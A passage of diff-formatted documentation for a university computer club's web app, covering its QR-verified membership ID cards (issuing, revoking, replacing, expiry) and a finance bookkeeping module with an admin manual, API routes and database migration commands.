+> - Committee ID Card Generator: `https://ndubcc.pages.dev/admin/committee.html#idcard`
+
+---
+
+## Screenshots
+
+![Admin ID-card page and generator workspace](screenshots/id%20card%20page.png)
+
+The workspace previews the card and provides member selection, photo framing,
+verification status and print controls. The resulting membership card carries
+a QR that resolves to the public verification page below.
+
+![Public ID-card verification page](screenshots/pg-16-id-verify.png)
+
+---
+
+## 👤 For Members
+
+### 1. Become a member (first time)
+
+1. Go to the NDUBCC website and click **Join Now**.
+2. Fill in the membership form with your **NDUB student email**
+   (`@ndub.edu.bd` / `@student.ndub.edu.bd`), name, student ID, program, etc.
+3. Upload the required files: **registration PDF**, **PP photo**, **signature**.
+4. Submit. Your application is created with status **Pending**.
+5. Wait for the club to review your application. You will be notified once it is
+   **Approved** and your **Club ID** (`CC…`) has been assigned.
+
+> Your ID card can only be produced **after** your application is approved.
+
+### 2. Receive your ID card
+
+1. The club admin generates and prints your card.
+2. Collect your physical card from the Moderator's Office / club authority.
+3. The **back of the card** carries a **QR code**. It contains only one thing:
+   the official verification link, e.g.
+
+   ```
+   https://ndubcc.pages.dev/verify/vfy_8Kx72mP4qR9…
+   ```
+
+   No personal data (phone, email, address, etc.) is stored in the QR.
+
+### 3. Check that your card is genuine / let others verify you
+
+Anyone — you, a club official, an event desk — can verify the card with any
+smartphone camera:
+
+1. Open the phone camera and point it at the QR on the **back** of the card.
+2. Tap the link that appears. It opens the **official NDUBCC verification page**.
+3. Read the result:
+
+   | Screen | Meaning |
+   |---|---|
+   | ✅ **VERIFIED MEMBER** (green) | The card is authentic and currently active. |
+   | ⚠️ **MEMBERSHIP EXPIRED** (orange) | The record exists but the validity date has passed. |
+   | ⛔ **CARD REVOKED** (red) | NDUBCC has revoked this card — do not accept/use it. |
+   | ⛔ **CARD REPLACED** (red) | A replacement card was issued; this old card is no longer valid. |
+   | ❌ **INVALID** (red) | The QR does not match any NDUBCC membership record. |
+
+   For a valid card the page shows: photo, name, NDUB ID, membership (club) ID,
+   program, status, and *Valid Until* — nothing else. Contact details and
+   application documents are **never** shown publicly.
+
+4. There is no way to verify a card "by hand" — the token is unique to each
+   printed card and lives only in its QR. If you can't scan the QR, ask the
+   club office to check the card from the admin dashboard.
+
+### 4. If your card is lost or stolen
+
+1. Report the loss **immediately** to the Moderator's Office
+   (see the contact info printed on the card back).
+2. The admin will **revoke** the lost card — its QR instantly stops verifying,
+   even though the physical card is still out there.
+3. Request a replacement (a specified fee may apply, per club policy).
+4. The admin issues a **replacement**: you get a new card with a new QR that
+   verifies as **ACTIVE**. The old card will always show *CARD REPLACED* if
+   someone scans it.
+5. When your membership expires :
+- Membership validity is tied to your **admission year**: a student belongs
+to NDUB for **4 years**, so the countdown starts from the year you were
+admitted in (typed on the join form). The expiry is ALWAYS **31 December**
+of (admission year + 4) — the semester part (Spring/Fall) does not matter:
+
+  | Admission semester | Membership valid until |
+  |---|---|
+  | Fall-22 (admitted 2022) | **31 December 2026** |
+  | Spring-26 (admitted 2026) | **31 December 2030** |
+
+- After that date the verification page shows **MEMBERSHIP EXPIRED**.
+- Contact the club to renew. The admin can then restore/reactivate your
+card or issue a new one.
+
+---
+
+## 🛠️ For Admins
+
+**Prerequisites:** an admin account with NDUB domain email, and the
+membership management permission. Log in at
+[`/admin/login.html`](https://ndubcc.pages.dev/admin/login.html).
+
+### 1. Approve the membership application
+
+1. Go to **Admin → Membership**.
+2. Open the **Pending** tab and review the application (🔍 button shows all
+   details, files, photo, signature).
+3. Click **Approve**. A **Club ID** (`CC…`) is assigned automatically.
+4. The applicant now moves to the **Approved** tab and can receive an ID card.
+
+### 2. Generate the ID card
+
+1. Go to **Admin → Membership → Approved** and click **ID Card**
+   (or open **Admin → ID Cards** and pick the member from the list).
+   Both open the ID-card workspace at `/admin/bulk-idcard.html`.
+2. The card preview loads automatically:
+   - **Front:** photo, name, program, NDUB ID, club ID, moderator signature.
+   - **Back:** notes, contact info, the **verification QR** — generated
+     automatically from the member's secure verification URL — and the
+     member's **Club ID printed directly under the QR**, so the card can be
+     identified by eye as well as by scan. You do not create the QR yourself.
+3. The status line under the card shows the membership ID and the current
+   verification state (e.g. `active`). First generation creates the card's
+   verification credential and marks the card as **generated** when printed.
+
+### 3. Frame the photo
+
+1. With a member loaded, the **Photo framing** panel appears on the left.
+2. **Drag the photo** inside the orange frame to choose the visible part.
+3. Use the **zoom slider** (0.5×–3×) to enlarge or shrink.
+4. Click **Save** — the framing is stored and reused for reprints.
+5. **Reset = undo unsaved edits.** It puts the photo back to the position
+   **last saved** for this member (an "unsaved" badge appears while you have
+   edits that are not saved yet). Only when the member has **no saved framing
+   at all** does Reset return to the centered 1× default — an accidental drag
+   never wipes a position you already saved.
+
+### 4. Print / export the card
+
+1. Click **Print Card**.
+2. In the browser print dialog choose **Save as PDF** (or a physical printer).
+3. The layout is fixed **CR80 size (85.6 mm × 54 mm)**:
+   - **Page 1** = card front, **Page 2** = card back (with the QR).
+   - Paper size in the dialog should be the default the page sets (90×60 mm);
+     print at **100% scale** — do not use "fit to page" or the card will not
+     be credit-card sized.
+4. Print the PDF on card stock / send it to the printer. The QR is rendered
+   at high resolution and stays scannable after normal laser printing.
+
+### 4a. Bulk ID Card Generator (previous members)
+
+Members who joined **before** this web app existed can be added and printed
+in bulk from **Admin → Bulk ID Cards** (`/admin/bulk-idcard.html`):
+
+1. Click **Add Member** — a modal opens.
+2. Fill in the **Student's Name**, **Program**, **NDUB ID** and **Batch**
+   (e.g. `CSE-22`, `cse22` or `22` — the 2-digit year is extracted
+   automatically), optionally the **Admission Semester**, and upload the
+   member's **photo**.
+3. Click **Save & Add Another** to keep entering members one after another,
+   or **Save Member** to finish. Every entry is stored in the database as an
+   **approved** member with an auto-generated **Club ID**
+   (`CC + admission year + expiry year  + batch year + last 5 digits of the NDUB ID`).
+4. Tick / untick members in the list to choose which cards to print.
+5. For each member, select them in the list and frame the photo exactly like
+   in the single generator (drag + zoom + **Save**) — the framing is stored
+   per member and reused when printing, and **Reset** always returns to the
+   last saved position.
+6. Click **Print Selected**. The browser saves **one PDF per selected
+   member** (page 1 = front, page 2 = back with the QR **and the member's
+   Club ID printed under it**) — 4 selected members produce 4 PDFs. Choose
+   **Save as PDF** as the destination and keep the 90×60 mm paper size.
+
+> **Admin → ID Cards** is the single ID-card workspace **and** the bulk
+> generator in one page: print one member or many — the same framing,
+> preview and PDF pipeline is used for both.
+
+### 4b. Committee ID Card Generator (executive committee)
+
+Committee members get their own portrait CR80 cards from
+**Admin → Committee → Generate Committee ID Card**
+(`/admin/committee.html#idcard`):
+
+- **Preview** — the front (photo, name, designation, committee number,
+  Club ID pill) and the back (verification QR + **Club ID printed under
+  it**, contact panel) sit **side by side on desktop**; on phones they
+  stack vertically. On narrow laptop windows the pair scales down instead
+  of stacking, so the side-by-side orientation is kept at every desktop
+  width.
+- **Photo (two images per member)** — the committee member has a 1:1
+  **website photo** (shown in the site grid / lists) and a **4:3 transparent
+  ID-card cut-out** used only on the card. Upload the cut-out in
+  **Admin → Committee → Add/Edit Member → ID Card Photo**:
+  - **Auto remove background** is ON by default — any clear photo works.
+    A self-hosted **Google MediaPipe Selfie Segmenter** (Apache-2.0) runs
+    **entirely in your browser**: it detects the person, removes the
+    background, soft auto-crops to the person with ~8% padding and uploads a
+    transparent PNG. First use downloads the ~250 KB model once (cached
+    afterwards). **Nothing is ever uploaded for processing.**
+  - Turn the switch **off** when the photo is already a transparent cut-out
+    or the original background should stay (the file is then just converted
+    to PNG if needed).
+  - The **Delete** button next to each photo removes the file from R2 storage
+    too (deleting the cut-out also resets that member's photo framing).
+- **Photo framing** — same drag / scroll-zoom / slider tools as the
+  membership cards. Framing is **saved on the committee member row**
+  (Save button), and **Reset restores the last saved position** — not the
+  factory default.
+- **QR is automatic** — the committee member is matched against the
+  approved membership list by **Student ID** (normalized name as fallback).
+  The QR encodes that member's verification URL; if no match exists it
+  falls back to the club website so a card never prints a dead QR. The
+  **Club ID** shown on the front pill and under the QR comes from the same
+  match.
+- **Print Selected** — tick members, choose the output under **Print
+  Settings**: **individual PDFs** (one per member: page 1 front, page 2
+  back), **1 interleaved merged PDF** (front + back per member in order) or
+  **2 grouped PDFs** (all fronts, then all backs). Pages are exact CR80
+  (53.98 × 85.6 mm) with zero margin — print at 100% scale.
+
+> **Reprints are safe:** reopening the generator or reprinting the same card
+> does **not** change the QR — the same verification token is reused, so the
+> printed QR always matches what's already on the member's card.
+
+### 5. Manage verification from the Membership page
+
+Open **Admin → Membership**. The **Card / Verification** column shows per member:
+
+- **Verification status badge** — `active`, `expired`, `revoked`, `replaced`,
+  or `no card yet`
+- **Valid until** date
+- **Last verified** timestamp and total **scan count**
+
+Actions for approved members:
+
+| Button | Action | Effect |
+|---|---|---|
+| 🖹 **ID Card** | Open the ID-card workspace for this member | — |
+| 📱 **QR (green)** | **View Verification** — opens the public verification page of this card in a new tab | — |
+| ⛔ **Ban (red)** | **Revoke Card** — card is marked revoked | The printed QR immediately verifies as *REVOKED*; no reprint needed. |
+| ↩️ **Undo (grey)** | **Restore** — reactivate a revoked/replaced card | The card verifies as *ACTIVE* again. |
+| 🔁 **Exchange (orange)** | **Issue Replacement** — e.g. lost card, re-print with new QR | The old card's QR becomes permanently *REPLACED* and a modal shows the **new verification URL + QR** to print on the replacement card. |
+
+These controls are **admin-only** — public visitors can never change any
+verification state; they can only read it.
+
+### 6. Typical lifecycle
+
+```
+Application approved
+        │
+        ▼
+  Generate ID card ──► card printed, QR active until end of the
+        │                              4-year admission-year countdown
+        │                              (always ends 31 December,
+        │                               e.g. Fall-22 admit → 31 Dec 2026)
+        │
+        ├─ card lost ──► Revoke ─► Issue Replacement ─► new QR active, old QR dead
+        │
+        ├─ misuse ────► Revoke (restore later if needed)
+        │
+        └─ countdown ends ─► status shows EXPIRED ─► renew with the member,
+                              then Restore or Issue Replacement
+```
+
+### 7. Verification data (what the system records)
+
+For every card the system keeps (visible to admins on the Membership page):
+
+- Issued date, valid-until date
+- Revoked / replaced timestamps
+- Last verification time and how many times the QR was scanned
+  (only the counter is stored — no visitor identity data is collected)
+
+---
+
+## ❓ FAQ
+
+**Does the QR contain my personal data?**
+No. It contains only the verification URL with a random token. All information
+shown on the verification page comes from the club's database at scan time.
+
+**Someone scanned my card — does that change its status?**
+No. Scanning only *reads* the state. Only admins can change it.
+
+**Can a member fake a verification page?**
+No. The result always comes from the NDUBCC server; the page clearly states
+it is the official NDUBCC verification. Anything else is not authentic.
+
+**How long is my membership valid?**
+Four years counted from your **admission year** on the join form — the same
+time you spend as an NDUB student. Membership always ends on **31 December**
+of (admission year + 4).
+
+**I printed a card before a website update — does the QR still work?**
+Yes. Verification tokens are permanent for the card's lifetime; normal website
+updates do not invalidate printed cards.
+
+**The photo on the verification page is missing.**
+The photo appears only while the card is **active** and only if the member
+uploaded one. Expired/revoked cards show no photo.
+
+---
+
+## 🔧 Notes for developers / deployment
+
+- Verification table: `membership_verifications` (D1) — see
+  `schema.sql` / `migrations/2026-09-21-membership-verifications.sql`.
+- Public API: `GET /api/verify/<token>`; page route `/verify/<token>`
+  (rewritten by `functions/_middleware.js`).
+- Admin API: `GET /api/admin/membership/:id/idcard`,
+  `POST /api/admin/membership/:id/verification` (`revoke` / `restore` / `replace`).
+- Environment variables (see `wrangler.toml` + README):
+  `PUBLIC_BASE_URL`, `IDCARD_VALID_YEARS=4` (membership lifetime in years;
+  expiry is always 31 December of admission year + 4 when a semester is
+  parsed, otherwise counted from the issue date), and the secret `IDCARD_SECRET`
+  (set with `npx wrangler pages secret put IDCARD_SECRET --project-name ndubcc`).
+- Validity rule: `validUntilFromSemester()` in `functions/api/[[path]].js` —
+  always expires 31 December of (admission year + `IDCARD_VALID_YEARS`);
+  unparsable/legacy semester values fall back to issue date + `IDCARD_VALID_YEARS`.
+- One-time production migration:
+
+  ```bash
+  npx wrangler d1 execute ndubcc-db --remote --file=migrations/2026-09-21-membership-verifications.sql
+  ```
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-5"></a>
+
+# Source document 5: `docs/05-Finances-System.md`
+
+# Finances System (Club Finance Tracker)
+
+> Added 18 October 2026. A **bookkeeping** module for the club treasurer — it
+> records what the club **spends** and derives what the club **earns** from the
+> RSVP payment confirmations that already exist. It never moves money and never
+> replaces the bKash/Nagad wallets; it is the ledger behind them.
+
+---
+
+## 1. At a glance
+
+| | |
+|---|---|
+| **Where** | Admin sidebar → **Finances** (`/admin/finances.html`) — between Committee and Highlights |
+| **Who** | Admins & Super Admins by default; Executives only with the granular `finances.*` permissions (below) |
+| **Income side** | **Never typed in and never stored** — derived live from `event_rsvps` (`pay_confirmed = 1` = confirmed, `pay_channel IS NOT NULL AND pay_confirmed != 1` = pending). A derived income can never contradict the checkout records |
+| **Expense side** | `event_expenses` table — per-event or club-wide, 7 categories |
+| **Budgets** | `finance_budgets` — combined or per-category plans for a term or single event, with live utilization |
+| **Terms** | `club_terms` — semester windows ("Fall 26") that bound every report |
+| **Audit** | Every mutation is written to the **Security Log**; edits/deletes/budget changes additionally require the admin's **own password** (SEC-020). Admin emails in audit details display as the saved admin name; password `login_ok` rows intentionally show the login email. |
+| **Report** | `GET /api/admin/finances/report.xlsx` — native Excel workbook with Event Money, Expense and Budget worksheets |
+
+![Finances overview — term cards, budget utilization bars and the expenses table](screenshots/fin-01-finances-overview.png)
+
+---
+
+## 2. The screen
+
+The page follows the shared admin shell (topbar, sidebar, themes) and uses
+theme tokens for surfaces and text. Its four overview cards reuse the dashboard
+stat-card skin hooks and semantic income/pending/expense/net classes, so each
+skin supplies its own background treatment, iconography and accent color. Icons
+animate subtly on hover/focus; reduced-motion settings disable the animation.
+The cards are 4 columns on desktop and a 2 × 2 grid on tablet/phone. Their
+compact mobile sizing preserves the same order: confirmed income / pending
+income, then expenses / net balance. The rest of the page is also responsive;
+finance ledgers become labeled cards instead of requiring horizontal scrolling.
+
+The four cards are **Confirmed income** (sack-dollar icon, approved/income
+skin), **Pending income** (hourglass icon, pending skin), **Expenses** (receipt
+icon, highlights/expense skin) and **Net balance** (balance-scale icon,
+events/net skin). Their desktop cards are at least 104 px tall with 14–16 px
+padding; compact phone cards are at least 90 px tall, with smaller icons and
+text. The stat-card hooks determine theme-skin colors, rather than hardcoded
+finance-specific backgrounds.
+
+### 2.1 Overview tiles
+
+| Tile | Meaning |
+|---|---|
+| **Confirmed income** | Σ `pay_fee` over `event_rsvps` rows with `pay_confirmed = 1` (not cancelled), inside the selected term. This is the same aggregate the check-in page already shows as *collected* |
+| **Pending income** | Money where a `pay_channel` exists but `pay_confirmed != 1` — submitted TrxIDs awaiting the admin tick |
+| **Expenses** | Σ all `event_expenses.amount` inside the term, including budget-funded expenses |
+| **Net balance** | Confirmed registration income − registration-funded expenses only. Expenses marked **Expense paid from budget** still count against budget utilization, but do not reduce registration-income net again. Unchecked expenses reduce net. |
+
+The expense form's **Expense paid from budget** checkbox records the funding
+source. The funding classification appears in the expense ledger and Excel
+report. Budget-funded expenses are included in budget utilization/category bars;
+non-budget-funded expenses are not charged to a budget. This prevents the same
+budget-funded amount from being subtracted from registration income twice.
+
+The term selector (top right) filters **everything** on the page. `Terms`
+windows are inclusive ISO dates; events/expenses outside any term window show
+only under "(all terms)". Select a term to edit its date window or delete the
+term together with its budgets and dated expenses. Deletion requires both valid
+dates, no overlapping windows (and complete dates on every other term), a
+preview, matching server-side preflight and password confirmation; an ambiguous
+or changed scope is blocked. The toolbar keeps the term selector, New term,
+icon-only date-edit/delete controls and Export report on one row where space
+allows; it shortens labels on very narrow screens.
+
+On phones, the Expenses, Event money and Budget details tables become labeled
+record cards instead of requiring horizontal scrolling. The budget table hides
+the actions heading while retaining its action buttons.
+
+### 2.2 Budget utilization
+
+Budgets can target a **term/semester** or a **single event**. In either scope,
+admins can set one combined total (no category selector) or separate category
+budgets. Category budgets render in their category color. A combined budget bar
+is segmented by the actual expense categories, with a matching category
+legend; segments animate and brighten on hover/focus, and an accessible themed
+popover shows category amounts, percentages, spent, remaining (or over-budget)
+and total usage. Colors use the active theme plus category colors. Utilization
+warns at 90 % and turns red over 100 %. Existing term/category budgets are preserved
+by the scope migration. Setting or editing a budget requires the admin password
+and is audited; deletion also requires password confirmation and is audited.
+
+### 2.3 Tabs
+
+- **Expenses** — the full expense ledger with edit/delete actions.
+- **Event money** — per event: registrations, confirmed income (+ pending
+  breakdown), expenses, and the **net** per event.
+- **Budget Details** — term/event, total/category, budget, spent, used and budget edit/delete actions (when `finances.budget` is granted).
+
+---
+
+## 3. Recording expenses
+
+![Record expense modal](screenshots/fin-02-record-expense-modal.png)
+
+| Field | Rules |
+|---|---|
+| Title | required, ≤ 160 chars |
+| Amount (BDT) | required, > 0, decimals allowed |
+| Date | required; **cannot be in the future** (server-enforced) |
+| Category | `venue · prizes · refreshments · merch · transport · media · misc` |
+| Source | `cash · bkash · nagad · reimburse` |
+| Event | optional — omit for club-wide/general spending |
+| Paid by | optional email of who fronted the money |
+| Expense paid from budget | optional checkbox; checked expenses count toward the matching event/term budget but do not reduce registration-income net |
+| Receipt note | free-text reference ("receipt #A3") — **no file uploads** in v1 |
+
+**Corrections over deletes.** Editing needs the admin's password (the change is
+logged with the old → new amount); a **hard delete is the escape hatch**, also
+password-confirmed, super-admin friendly and equally audited — the
+recommended flow for mistakes is *edit*, so the books shrink silently never.
+
+---
+
+## 4. Permissions (RBAC)
+
+Super Admins always have full access. Executives and Admin accounts with
+explicit finance permissions are controlled by the three keys below. An Admin
+with no finance keys retains legacy full access; once any finance key is
+assigned, the grants constrain that Admin just like an Executive. The keys are
+seeded by
+[`migrations/2026-10-18-finances.sql`](../Computer-Club/migrations/2026-10-18-finances.sql)
+into the `admin_permissions` registry; grant them from **Admin Users**:
+
+| Key | Grants |
+|---|---|
+| `finances.view` | View all finance information and download the Excel report; no mutation actions |
+| `finances.record` | Record, edit and delete expenses (password-confirmed and audited); can download the workbook |
+| `finances.budget` | Create/edit/delete budgets and manage terms (password-confirmed and audited); can download the workbook |
+
+Each permission works independently: `finances.view` alone opens the page in
+read-only mode (all finance information and the workbook export are available,
+but no mutation buttons). `finances.record` grants expense controls;
+`finances.budget` grants budget and term controls. Super Admins always pass all
+capabilities. Admins without any finance grants retain full legacy access; an
+Admin with an explicit finance grant is constrained by the assigned grants.
+
+---
+
+## 5. API surface (all under `/api/admin/finances/…`)
+
+| Route | Method | Notes |
+|---|---|---|
+| `/overview[?term=<label>]` | GET | One round-trip powering the whole page |
+| `/expenses` | POST | Create (validated; future dates rejected) |
+| `/expenses/<id>` | PATCH | Edit — **password-confirmed**, audited |
+| `/expenses/<id>` | DELETE | Delete — **password-confirmed**, audited |
+| `/budgets` | POST | Create/upsert a term/event total or category budget — **password-confirmed**, audited |
+| `/budgets/<id>` | PATCH | Edit scope, category and amount — **password-confirmed**, audited |
+| `/budgets/<id>` | DELETE | Delete — **password-confirmed**, audited |
+| `/terms` | POST | Create a term (unique labels; optionally make it active) |
+| `/terms/<label>` | PATCH | Update date window — **password-confirmed**, audited; overlap blocked |
+| `/terms/<label>/delete-preview` | GET | Preview budget and expense counts; blocks missing/overlapping windows |
+| `/terms/<label>` | DELETE | First request verifies the preview counts and total without deleting; second request confirms the same preview with a password, then atomically deletes term + budgets + dated expenses — audited |
+| `/report.xlsx[?term=<label>]` | GET | Excel-compatible workbook (`.xlsx`) with Event Money, Expense and Budget worksheets |
+
+All of them run through `requireAuth` + the shared finance permission gate, so
+client-side visibility is only a convenience; API authorization remains
+server-side for Executive and finance-scoped Admin accounts.
+
+---
+
+## 6. The Excel workbook
+
+`Export report` downloads a native `.xlsx` workbook with three separate,
+filterable worksheets. Numeric counts and money values are stored as numbers;
+column headers are bold, the header row stays frozen while scrolling, and each
+worksheet includes an autofilter.
+
+| Worksheet | Columns |
+|---|---|
+| **Event Money** | Event, Date, Registrations, Confirmed income, Pending income, Expenses, Net (budget-funded expense amounts do not reduce registration-income net) |
+| **Expense** | Date, Event, Category, Title, Amount, Source, Funding, Paid by, Recorded by, Receipt note |
+| **Budget** | Scope, Target, Budget type, Category, Budget, Spent, Used, Budget mode (combined/category breakdown rows included) |
+
+The selected term filters the workbook just like the finance page. Choosing
+"(all terms)" exports all available rows. Event expense totals only include
+expenses assigned to that event; club-wide expenses remain listed on the Expense
+worksheet.
+
+---
+
+## 7. Deployment
+
+1. Apply all finance migrations in order (all are idempotent): base schema and
+   permissions; expense idempotency; budget scopes; permission-label update;
+   then the expense-funding migration in step 4. The base migration creates
+   legacy `club_budgets`; the scope migration creates `finance_budgets` and
+   copies the existing term/category rows. The current app uses
+   `finance_budgets` after that scope migration.
+
+   **Base finance migration:**
+
+   ```bash
+   # production
+   npx wrangler d1 execute <database-name> --remote \
+     --file=Computer-Club/migrations/2026-10-18-finances.sql
+   # local dev
+   npx wrangler d1 execute <database-name> --local \
+     --file=Computer-Club/migrations/2026-10-18-finances.sql
+   ```
+
+   It creates `club_terms`, `event_expenses`, `club_budgets` and seeds the
+   three executive permission keys. Apply the follow-up finance idempotency
+   migration as well:
+
+   ```bash
+   npx wrangler d1 execute <database-name> --remote --file=Computer-Club/migrations/2026-10-18-finance-idempotency.sql
+   # local dev: use --local instead of --remote
+   ```
+
+   This keeps expense retry tokens out of the visible ledger and removes the
+   synthetic `__dedup__` rows created by the earlier implementation.
+
+   Apply the scoped-budget migration after the original finance and idempotency
+   migrations. It creates `finance_budgets` and copies all existing term/category
+   budgets without discarding their amounts. Run it locally with `--local` and
+   remotely with `--remote`:
+
+   ```bash
+   npx wrangler d1 execute <database-name> --remote --file=Computer-Club/migrations/2026-10-20-finance-budget-scopes.sql
+   ```
+
+   Apply the permission-label migration as well; it updates the existing D1
+   registry so Admin Users displays view/export and budget-management labels:
+
+   ```bash
+   npx wrangler d1 execute <database-name> --remote --file=Computer-Club/migrations/2026-10-20-finance-view-export-permission.sql
+   ```
+
+   The canonical `Computer-Club/schema.sql` includes the permissions registry,
+   finance tables, and indexes. Term deletion remains password-confirmed and is
+   available to `finances.budget` users.
+
+2. No new bindings, secrets, environment variables or Worker deployments — the
+   routes live in the existing Pages Function and the page in the existing
+   admin shell (PWA already picks it up: the sidebar lists Finances and the
+   admin SW serves the shell for any `/admin/*` route).
+
+3. New accounts receive no finance permissions by default. Grant the `finances.*`
+   keys from **Admin Users** (see §4); existing accounts keep their current
+   permissions unless an administrator changes them.
+
+4. Apply the expense-funding migration after the finance tables exist; existing
+   expense rows default to registration-income funding and retain prior net
+   behavior:
+
+   ```bash
+   npx wrangler d1 execute <database-name> --remote --file=Computer-Club/migrations/2026-10-21-finance-expense-funding.sql
+   # local dev: use --local instead of --remote
+   ```
+
+## 8. Related files
+
+| Path | Purpose |
+|---|---|
+| `Computer-Club/admin/finances.html` | The screen (theme-adaptive, responsive) |
+| `Computer-Club/migrations/2026-10-18-finances.sql` | Creates `club_terms`, `event_expenses`, legacy `club_budgets`; seeds finance permissions |
+| `Computer-Club/migrations/2026-10-18-finance-idempotency.sql` | Expense retry idempotency and removal of obsolete synthetic rows |
+| `Computer-Club/migrations/2026-10-20-finance-budget-scopes.sql` | Creates `finance_budgets`; copies term budgets from `club_budgets` |
+| `Computer-Club/migrations/2026-10-20-finance-view-export-permission.sql` | Update existing finance permission labels/descriptions |
+| `Computer-Club/migrations/2026-10-21-finance-expense-funding.sql` | Add the expense funding-source flag |
+| `Computer-Club/functions/api/[[path]].js` | `/api/admin/finances/**` routes + RBAC |
+| `Computer-Club/admin/assets/admin.js` | Sidebar entry + permission labels/labels map |
+| `Computer-Club/admin/users.html` | Finances permission checkboxes |
+| `tests/test-calendar-and-finances.mjs` | Static + unit QA for this module |
+
+
+
+<div class="pagebreak"></div>
+
+
+# Finance System Admin Manual
+> Owner: Treasurer / authorized admins <br>
+> Page: `/admin/finances.html` <br>
+> API: `/api/admin/finances/**` <br>
+> First added: 18 October 2026 <br>
+> Companion doc: `docs/05-Finances-System.md` (module design) <br>
+> Audience: club treasurer, authorized admins, executives with explicit grants
+
+---
+
+## 1. What this page is
+
+The Finances page is the club treasurer's bookkeeping cockpit.
+
+- It **records club spending** only.
+- It **derives club income** from approved event RSVP payment confirmations — income is never typed in here.
+- It never moves real money and never replaces the bKash/Nagad wallets. It is the ledger behind them.
+
+Treat the page as a term-scoped finance view: pick a term, and everything on the screen updates to that term's window.
+
+---
+
+## 2. Who can use it
+
+| Account | Default access |
+|--------|---------------|
+| Super Admin | Full access — view, expense, budget/term, export |
+| Admin | Full access if no finance grant is assigned; otherwise limited to whatever finance grants are given |
+| Executive | Only what a Super Admin explicitly grants |
+
+Finance is controlled by three permission keys:
+
+- `finances.view` — see all finance information and download the Excel report; no mutation buttons
+- `finances.record` — record, edit, and delete expenses; download the workbook
+- `finances.budget` — create, edit, and delete budgets and manage terms; download the workbook
+
+The sidebar shows only the area you are permitted to use, but hiding a button is only a convenience: the API still enforces access server-side.
+
+If you need a permission you do not have, ask a Super Admin to adjust your grants in **Admin Users**.
+
+---
+
+## 3. First-time use
+
+1. Sign in to the admin panel.
+2. Open **Finances** in the sidebar.
+3. If this is your first visit, take the built-in tour (the welcome modal offers it, or press **?** in the topbar). The tour highlights the tiles, term selector, budgets, expense recording, event money, and export.
+
+---
+
+## 4. The screen layout
+
+### 4.1 Header
+
+Across the top you have the page title and one toolbar row:
+
+- **Term selector** — pick a term or `(all terms)`
+- **New term** — create a semester label
+- **Edit term** — change the dates on the selected term
+- **Delete term** — safely remove a term with its dated expenses and budgets
+- **Export Excel report** — download the treasurer workbook
+
+The toolbar stays in one row on desktop and collapses to a stacked toolbar on phones. The export button label shortens on very narrow screens.
+
+### 4.2 Overview tiles
+
+Right under the header, four tiles show the term totals:
+
+1. **Confirmed income** — green
+2. **Pending income** — amber
+3. **Expenses** — red
+4. **Net balance** — green/red
+
+On desktop these sit in a four-column row. On phones they use a **2×2 grid** in this order:
+```
+-------------------------------------
+| Confirmed income | Pending income |
+|------------------|----------------|
+| Expenses         |  Net balance   |
+-------------------------------------
+```
+### 4.3 Budgets panel
+
+Below the tiles is a budgets summary with utilization bars. It opens with **Set budget** when you are allowed to manage budgets. Each bar shows spent vs budget, warns amber at 90%+, and turns red past 100%.
+
+### 4.4 Tabs
+
+The page has three tabs:
+
+- **Expense** — the expense ledger
+- **Event Money** — per-event registrations, income, expenses, and net
+- **Budget Details** — scoped budgets with spent, used, and edit/delete actions when allowed
+
+---
+
+## 5. Term selector
+
+The term selector is the main filter for the whole page.
+
+1. Open the dropdown.
+2. Choose a term like `Fall 26`, or choose `(all terms)`.
+3. Everything updates: tiles, budgets, expense list, event money, and export.
+
+**Term windows are inclusive ISO dates.** For example, a term from `2026-08-01` to `2026-12-31` includes both boundary dates.
+
+Records outside every term window appear only under `(all terms)`. That is expected — it means there is spending or income outside the defined semester windows.
+
+The active term is marked in the selector with a bullet.
+
+---
+
+## 6. Overview tiles explained
+
+### 6.1 Confirmed income
+
+This is **derived** from RSVP payment confirmations. It sums the confirmed registration fees for events inside the selected term.
+
+It matches the “collected” figure you already see elsewhere for confirmed payments. It is not entered on this page.
+
+### 6.2 Pending income
+
+This shows money where a payment channel was submitted but the payment has not yet been confirmed. These are transaction IDs waiting for the admin tick.
+
+### 6.3 Expenses
+
+This is the sum of all recorded expenses in the term, including expenses marked **Expense paid from budget**.
+
+### 6.4 Net balance
+
+**Net balance = confirmed registration income − registration-funded expenses.**
+
+Read it carefully:
+
+- Expenses marked **Expense paid from budget** still count against budget utilization.
+- They do **not** reduce registration-income net again.
+- Only expenses **not** marked as budget-funded reduce net balance.
+
+That keeps the same budget-funded money from being subtracted twice.
+
+---
+
+## 7. Recording an expense
+
+Open **Record expense** to log spending.
+
+### 7.1 Fields
+
+| Field | Notes |
+|-------|-------|
+| Title | Required, up to 160 characters |
+| Amount (BDT) | Required, greater than 0, decimals allowed |
+| Date | Required, cannot be in the future (server-enforced) |
+| Category | One of the supported categories |
+| Source | Payment source used |
+| Event | Optional; leave empty for club-wide / general spending |
+| Paid by | Optional email of who fronted the money |
+| Expense paid from budget | Optional checkbox; marks the expense as budget-funded |
+| Receipt note | Optional free-text reference, for example `receipt #A3` |
+
+Categories:
+
+- venue
+- prizes
+- refreshments
+- merch
+- transport
+- media
+- misc
+
+Sources:
+
+- Cash
+- bKash
+- Nagad
+- Reimburse
+
+### 7.2 Expense paid from budget
+
+Use this checkbox when the expense should count toward a term or event budget.
+
+Effects:
+
+- It counts toward **budget utilization** and the gross **Expenses** total.
+- It is **excluded** from the **Net balance** deduction.
+- It is labeled in the expense ledger and in the Excel report.
+
+If the checkbox is left off, the expense reduces net balance from registration income.
+
+### 7.3 Minimal example
+
+1. Title: `Prize hampers`
+2. Amount: `2500`
+3. Date: today
+4. Category: `prizes`
+5. Source: `cash`
+6. Event: choose the event if this was for one event, otherwise leave blank
+7. Expense paid from budget: check if the club wants it charged to the budget
+8. Receipt note: `PM-04`
+
+Then save.
+
+---
+
+## 8. Editing and deleting expenses
+
+Editing and deleting affect money, so they require your password.
+
+### 8.1 Editing
+
+1. Click the edit icon on the expense row.
+2. Change what needs changing.
+3. Confirm with your password.
+4. Save.
+
+The change is logged in the Security Log.
+
+**Important:** when you edit, the funding checkbox keeps its existing value unless you change it explicitly. If you open an expense that was marked as budget-funded, the checkbox stays checked.
+
+### 8.2 Deleting
+
+1. Click the delete icon on the expense row.
+2. Read the confirmation text.
+3. Confirm with your password.
+
+A hard delete is the escape hatch for mistakes. The recommended daily flow is edit, not delete, so books do not shrink silently.
+
+---
+
+## 9. Event money tab
+
+This tab shows **per event**:
+
+- Registrations
+- Confirmed income
+- Pending income (shown as a small breakdown under confirmed income when present)
+- Expenses
+- Net
+
